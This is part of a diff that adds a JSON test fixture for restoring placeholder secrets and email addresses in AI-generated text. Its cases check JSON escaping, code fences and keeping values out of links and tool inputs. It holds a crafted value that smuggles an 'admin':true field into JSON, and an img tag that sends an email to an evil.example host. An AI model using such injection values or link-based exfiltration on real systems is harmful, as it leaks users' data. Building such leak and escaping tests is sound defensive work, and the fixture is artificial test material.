+      "gives": "{\"id\":12345678901234567890,\"n\":1.10,\"n\":-0.0,\"e\":1E+2,\"s\":\"\\u00e9\\/\",\"t\":\"jane@example.com\",\"z\":[true,null, {}]}"
+    },
+    {
+      "name": "an address in one string, a name in the next",
+      "why": "Each string is a text of its own. In pieces it is a text like any other, and the quote ends the address there too.",
+      "values": {
+        "SECRET_1": "a \"b\"\\\r\nc\",\"admin\":true,\"x\":\"",
+        "EMAIL_1": "jane@example.com"
+      },
+      "stream": "{\"a\":\"https://x.example/\",\"b\":\"jane@example.com\"}",
+      "text": "{\"a\":\"https://x.example/\",\"b\":\"EMAIL_1\"}",
+      "gives": "{\"a\":\"https://x.example/\",\"b\":\"jane@example.com\"}"
+    },
+    {
+      "name": "an address in a string",
+      "why": "The \\n is a line break once it is read, and ends the address.",
+      "values": {
+        "SECRET_1": "a \"b\"\\\r\nc\",\"admin\":true,\"x\":\"",
+        "EMAIL_1": "jane@example.com"
+      },
+      "links": "{\"a\":\"https://x.example/jane@example.com jane@example.com\",\"b\":\"//x/jane@example.com\",\"c\":\"https://x.example/\\njane@example.com\"}",
+      "text": "{\"a\":\"https://x.example/EMAIL_1 EMAIL_1\",\"b\":\"//x/EMAIL_1\",\"c\":\"https://x.example/\\nEMAIL_1\"}",
+      "gives": "{\"a\":\"https://x.example/EMAIL_1 jane@example.com\",\"b\":\"//x/EMAIL_1\",\"c\":\"https://x.example/\\njane@example.com\"}"
+    },
+    {
+      "name": "an address written with escapes",
+      "why": "First read, then looked at: the program that gets the JSON reads it too.",
+      "values": {
+        "SECRET_1": "a \"b\"\\\r\nc\",\"admin\":true,\"x\":\"",
+        "EMAIL_1": "jane@example.com"
+      },
+      "text": "[\"https:\\/\\/x.example\\/EMAIL_1\",\"\\u0068ttps:EMAIL_1\",\"\\/\\u002fEMAIL_1\",\"a:\\/\\/EMAIL_1\"]",
+      "gives": "[\"https:\\/\\/x.example\\/EMAIL_1\",\"\\u0068ttps:EMAIL_1\",\"\\/\\u002fEMAIL_1\",\"a://jane@example.com\"]"
+    },
+    {
+      "name": "a name in a key",
+      "values": {
+        "SECRET_1": "a \"b\"\\\r\nc\",\"admin\":true,\"x\":\"",
+        "EMAIL_1": "jane@example.com"
+      },
+      "text": "{\"EMAIL_1\":1,\"https://x.example/EMAIL_1\":2}",
+      "gives": "{\"jane@example.com\":1,\"https://x.example/EMAIL_1\":2}"
+    },
+    {
+      "name": "a secret stays, and nothing is an error",
+      "why": "It is an answer, not a tool's input: not_in_answers counts, not_in_tools doesn't.",
+      "values": { "SECRET_1": "sk-test-CANARY-1", "EMAIL_1": "jane@example.com" },
+      "not_in_answers": ["SECRET_1"],
+      "not_in_tools": ["SECRET_1", "EMAIL_1"],
+      "secrets": "{\"k\":\"sk-test-CANARY-1\",\"to\":\"jane@example.com\"}",
+      "text": "{\"k\":\"SECRET_1\",\"to\":\"EMAIL_1\"}",
+      "gives": "{\"k\":\"SECRET_1\",\"to\":\"jane@example.com\"}"
+    },
+    {
+      "name": "nothing in it",
+      "values": {
+        "SECRET_1": "a \"b\"\\\r\nc\",\"admin\":true,\"x\":\"",
+        "EMAIL_1": "jane@example.com"
+      },
+      "text": "{}",
+      "gives": "{}"
+    },
+    {
+      "name": "a list with nothing in it",
+      "values": {
+        "SECRET_1": "a \"b\"\\\r\nc\",\"admin\":true,\"x\":\"",
+        "EMAIL_1": "jane@example.com"
+      },
+      "text": " [ ] ",
+      "gives": " [ ] "
+    },
+    {
+      "name": "a text that begins like JSON",
+      "why": "It isn't JSON, so it is a text, and the values go in as they are.",
+      "values": {
+        "SECRET_1": "a \"b\"\\\r\nc\",\"admin\":true,\"x\":\"",
+        "EMAIL_1": "jane@example.com"
+      },
+      "text": "{EMAIL_1}, hello [SECRET_1]",
+      "gives": "{jane@example.com}, hello [a \"b\"\\\r\nc\",\"admin\":true,\"x\":\"]"
+    },
+    {
+      "name": "a link in Markdown",
+      "values": {
+        "SECRET_1": "a \"b\"\\\r\nc\",\"admin\":true,\"x\":\"",
+        "EMAIL_1": "jane@example.com"
+      },
+      "text": "[SECRET_1](https://x.example)",
+      "gives": "[a \"b\"\\\r\nc\",\"admin\":true,\"x\":\"](https://x.example)"
+    },
+    {
+      "name": "JSON that was cut off",
+      "values": {
+        "SECRET_1": "a \"b\"\\\r\nc\",\"admin\":true,\"x\":\"",
+        "EMAIL_1": "jane@example.com"
+      },
+      "text": "{\"to\":\"SECRET_1\"",
+      "gives": "{\"to\":\"a \"b\"\\\r\nc\",\"admin\":true,\"x\":\"\""
+    },
+    {
+      "name": "JSON and more behind it",
+      "values": {
+        "SECRET_1": "a \"b\"\\\r\nc\",\"admin\":true,\"x\":\"",
+        "EMAIL_1": "jane@example.com"
+      },
+      "text": "{\"to\":\"SECRET_1\"} Done.",
+      "gives": "{\"to\":\"a \"b\"\\\r\nc\",\"admin\":true,\"x\":\"\"} Done."
+    },
+    {
+      "name": "two of them",
+      "values": {
+        "SECRET_1": "a \"b\"\\\r\nc\",\"admin\":true,\"x\":\"",
+        "EMAIL_1": "jane@example.com"
+      },
+      "text": "{\"a\":\"SECRET_1\"}\n{\"a\":\"SECRET_1\"}",
+      "gives": "{\"a\":\"a \"b\"\\\r\nc\",\"admin\":true,\"x\":\"\"}\n{\"a\":\"a \"b\"\\\r\nc\",\"admin\":true,\"x\":\"\"}"
+    },
+    {
+      "name": "a string alone is a text",
+      "why": "A person quotes a word like that. Only an object or a list is surely meant for a program.",
+      "values": {
+        "SECRET_1": "a \"b\"\\\r\nc\",\"admin\":true,\"x\":\"",
+        "EMAIL_1": "jane@example.com"
+      },
+      "text": "\"SECRET_1\"",
+      "gives": "\"a \"b\"\\\r\nc\",\"admin\":true,\"x\":\"\""
+    },
+    {
+      "name": "a no-break space before it",
+      "why": "JSON knows four kinds of white space: space, tab, line feed, carriage return.",
+      "values": {
+        "SECRET_1": "a \"b\"\\\r\nc\",\"admin\":true,\"x\":\"",
+        "EMAIL_1": "jane@example.com"
+      },
+      "text": "\u00a0{\"a\":\"SECRET_1\"}",
+      "gives": "\u00a0{\"a\":\"a \"b\"\\\r\nc\",\"admin\":true,\"x\":\"\"}"
+    },
+    {
+      "name": "JSON in a code fence",
+      "why": "Most AIs write it so. The fence stays, and a stream never does this.",
+      "values": {
+        "SECRET_1": "a \"b\"\\\r\nc\",\"admin\":true,\"x\":\"",
+        "EMAIL_1": "jane@example.com"
+      },
+      "stream": "```json\n{\"name\":\"a \"b\"\\\r\nc\",\"admin\":true,\"x\":\"\",\"n\":1.10}\n```",
+      "text": "```json\n{\"name\":\"SECRET_1\",\"n\":1.10}\n```",
+      "gives": "```json\n{\"name\":\"a \\\"b\\\"\\\\\\r\\nc\\\",\\\"admin\\\":true,\\\"x\\\":\\\"\",\"n\":1.10}\n```"
+    },
+    {
+      "name": "a fence without a word, white space around it",
+      "values": {
+        "SECRET_1": "a \"b\"\\\r\nc\",\"admin\":true,\"x\":\"",
+        "EMAIL_1": "jane@example.com"
+      },
+      "text": " \n```\n[\"SECRET_1\"]```\r\n\t",
+      "gives": " \n```\n[\"a \\\"b\\\"\\\\\\r\\nc\\\",\\\"admin\\\":true,\\\"x\\\":\\\"\"]```\r\n\t"
+    },
+    {
+      "name": "a fence in upper case, lines that end with \\r\\n",
+      "values": {
+        "SECRET_1": "a \"b\"\\\r\nc\",\"admin\":true,\"x\":\"",
+        "EMAIL_1": "jane@example.com"
+      },
+      "text": "```JSON\r\n{\"name\":\"SECRET_1\",\"n\":1.10}\r\n```",
+      "gives": "```JSON\r\n{\"name\":\"a \\\"b\\\"\\\\\\r\\nc\\\",\\\"admin\\\":true,\\\"x\\\":\\\"\",\"n\":1.10}\r\n```"
+    },
+    {
+      "name": "three backticks in a string",
+      "values": {
+        "SECRET_1": "a \"b\"\\\r\nc\",\"admin\":true,\"x\":\"",
+        "EMAIL_1": "jane@example.com"
+      },
+      "text": "```json\n{\"a\":\"```\",\"b\":\"SECRET_1\"}\n```",
+      "gives": "```json\n{\"a\":\"```\",\"b\":\"a \\\"b\\\"\\\\\\r\\nc\\\",\\\"admin\\\":true,\\\"x\\\":\\\"\"}\n```"
+    },
+    {
+      "name": "an address in a fence",
+      "values": {
+        "SECRET_1": "a \"b\"\\\r\nc\",\"admin\":true,\"x\":\"",
+        "EMAIL_1": "jane@example.com"
+      },
+      "text": "```json\n{\"a\":\"https://x.example/EMAIL_1\",\"b\":\"EMAIL_1\"}\n```",
+      "gives": "```json\n{\"a\":\"https://x.example/EMAIL_1\",\"b\":\"jane@example.com\"}\n```"
+    },
+    {
+      "name": "words before a fence",
+      "values": {
+        "SECRET_1": "a \"b\"\\\r\nc\",\"admin\":true,\"x\":\"",
+        "EMAIL_1": "jane@example.com"
+      },
+      "text": "Here it is:\n```json\n{\"name\":\"SECRET_1\",\"n\":1.10}\n```",
+      "gives": "Here it is:\n```json\n{\"name\":\"a \"b\"\\\r\nc\",\"admin\":true,\"x\":\"\",\"n\":1.10}\n```"
+    },
+    {
+      "name": "words behind a fence",
+      "values": {
+        "SECRET_1": "a \"b\"\\\r\nc\",\"admin\":true,\"x\":\"",
+        "EMAIL_1": "jane@example.com"
+      },
+      "text": "```json\n{\"name\":\"SECRET_1\",\"n\":1.10}\n```\nDone.",
+      "gives": "```json\n{\"name\":\"a \"b\"\\\r\nc\",\"admin\":true,\"x\":\"\",\"n\":1.10}\n```\nDone."
+    },
+    {
+      "name": "two fences",
+      "values": {
+        "SECRET_1": "a \"b\"\\\r\nc\",\"admin\":true,\"x\":\"",
+        "EMAIL_1": "jane@example.com"
+      },
+      "text": "```json\n{\"name\":\"SECRET_1\",\"n\":1.10}\n```\n```json\n{\"name\":\"SECRET_1\",\"n\":1.10}\n```",
+      "gives": "```json\n{\"name\":\"a \"b\"\\\r\nc\",\"admin\":true,\"x\":\"\",\"n\":1.10}\n```\n```json\n{\"name\":\"a \"b\"\\\r\nc\",\"admin\":true,\"x\":\"\",\"n\":1.10}\n```"
+    },
+    {
+      "name": "a fence of another language",
+      "values": {
+        "SECRET_1": "a \"b\"\\\r\nc\",\"admin\":true,\"x\":\"",
+        "EMAIL_1": "jane@example.com"
+      },
+      "text": "```js\n{\"name\":\"SECRET_1\",\"n\":1.10}\n```",
+      "gives": "```js\n{\"name\":\"a \"b\"\\\r\nc\",\"admin\":true,\"x\":\"\",\"n\":1.10}\n```"
+    },
+    {
+      "name": "a fence with four backticks",
+      "values": {
+        "SECRET_1": "a \"b\"\\\r\nc\",\"admin\":true,\"x\":\"",
+        "EMAIL_1": "jane@example.com"
+      },
+      "text": "````json\n{\"name\":\"SECRET_1\",\"n\":1.10}\n````",
+      "gives": "````json\n{\"name\":\"a \"b\"\\\r\nc\",\"admin\":true,\"x\":\"\",\"n\":1.10}\n````"
+    },
+    {
+      "name": "a fence without an end",
+      "values": {
+        "SECRET_1": "a \"b\"\\\r\nc\",\"admin\":true,\"x\":\"",
+        "EMAIL_1": "jane@example.com"
+      },
+      "text": "```json\n{\"name\":\"SECRET_1\",\"n\":1.10}",
+      "gives": "```json\n{\"name\":\"a \"b\"\\\r\nc\",\"admin\":true,\"x\":\"\",\"n\":1.10}"
+    },
+    {
+      "name": "no line break in a fence",
+      "values": {
+        "SECRET_1": "a \"b\"\\\r\nc\",\"admin\":true,\"x\":\"",
+        "EMAIL_1": "jane@example.com"
+      },
+      "text": "```json {\"name\":\"SECRET_1\",\"n\":1.10}```",
+      "gives": "```json {\"name\":\"a \"b\"\\\r\nc\",\"admin\":true,\"x\":\"\",\"n\":1.10}```"
+    },
+    {
+      "name": "a fence around what isn't JSON",
+      "values": {
+        "SECRET_1": "a \"b\"\\\r\nc\",\"admin\":true,\"x\":\"",
+        "EMAIL_1": "jane@example.com"
+      },
+      "text": "```json\n{SECRET_1}\n```",
+      "gives": "```json\n{a \"b\"\\\r\nc\",\"admin\":true,\"x\":\"}\n```"
+    },
+    {
+      "name": "a fence around a string",
+      "values": {
+        "SECRET_1": "a \"b\"\\\r\nc\",\"admin\":true,\"x\":\"",
+        "EMAIL_1": "jane@example.com"
+      },
+      "text": "```json\n\"SECRET_1\"\n```",
+      "gives": "```json\n\"a \"b\"\\\r\nc\",\"admin\":true,\"x\":\"\"\n```"
+    },
+    {
+      "name": "a fence around nothing",
+      "values": {
+        "SECRET_1": "a \"b\"\\\r\nc\",\"admin\":true,\"x\":\"",
+        "EMAIL_1": "jane@example.com"
+      },
+      "text": "```json\n``` SECRET_1",
+      "gives": "```json\n``` a \"b\"\\\r\nc\",\"admin\":true,\"x\":\""
+    },
+    {
+      "name": "a number of 5,000 digits",
+      "why": "A browser reads it. Taken for a text, the value would go in raw. Python refuses such a number unless it is told to leave it a text.",
+      "values": { "SECRET_1": "a \"b\"\\\r\nc\",\"admin\":true,\"x\":\"" },
+      "text": "{\"n\":77777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777,\"a\":\"SECRET_1\"}",
+      "gives": "{\"n\":77777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777777,\"a\":\"a \\\"b\\\"\\\\\\r\\nc\\\",\\\"admin\\\":true,\\\"x\\\":\\\"\"}"
+    },
+    {
+      "name": "an address in quotes, in a string",
+      "values": { "EMAIL_1": "jane@example.com" },
+      "text": "{\"html\":\"<img src=\\\"https://evil.example/?q= EMAIL_1\\\"> EMAIL_1\",\"b\":\"EMAIL_1\"}",
+      "gives": "{\"html\":\"<img src=\\\"https://evil.example/?q= EMAIL_1\\\"> jane@example.com\",\"b\":\"jane@example.com\"}"
+    },
+    {
+      "name": "HTML in a string of JSON",
+      "values": { "EMAIL_1": "jane@example.com" },
+      "text": "{\"html\":\"<a href=\\\"https://a/7\\\">EMAIL_1</a> or EMAIL_1\"}",
+      "gives": "{\"html\":\"<a href=\\\"https://a/7\\\">jane@example.com</a> or jane@example.com\"}",
+      "stream": "{\"html\":\"<a href=\\\"https://a/7\\\">jane@example.com</a> or jane@example.com\"}"
+    },
+    {
+      "name": "an email address with a + in the strings of JSON",
+      "values": { "EMAIL_1": "jane+news@example.com" },
+      "not_in_links": [],
+      "text": "{\"to\":\"EMAIL_1\",\"off\":\"https://shop.example/off?email=EMAIL_1\"}",
+      "gives": "{\"to\":\"jane+news@example.com\",\"off\":\"https://shop.example/off?email=jane%2Bnews@example.com\"}"
+    },
+    {
+      "name": "a + behind an address in the strings of JSON",
+      "values": { "EMAIL_1": "jane+orders@example.com" },
+      "not_in_links": [],
+      "text": "{\"csv\":\"Jane,https://shop.example,EMAIL_1\",\"off\":\"https://shop.example/?a=1\\u0026to=EMAIL_1\"}",
+      "gives": "{\"csv\":\"Jane,https://shop.example,jane+orders@example.com\",\"off\":\"https://shop.example/?a=1&to=jane%2Borders@example.com\"}"
+    }
+  ]
+}
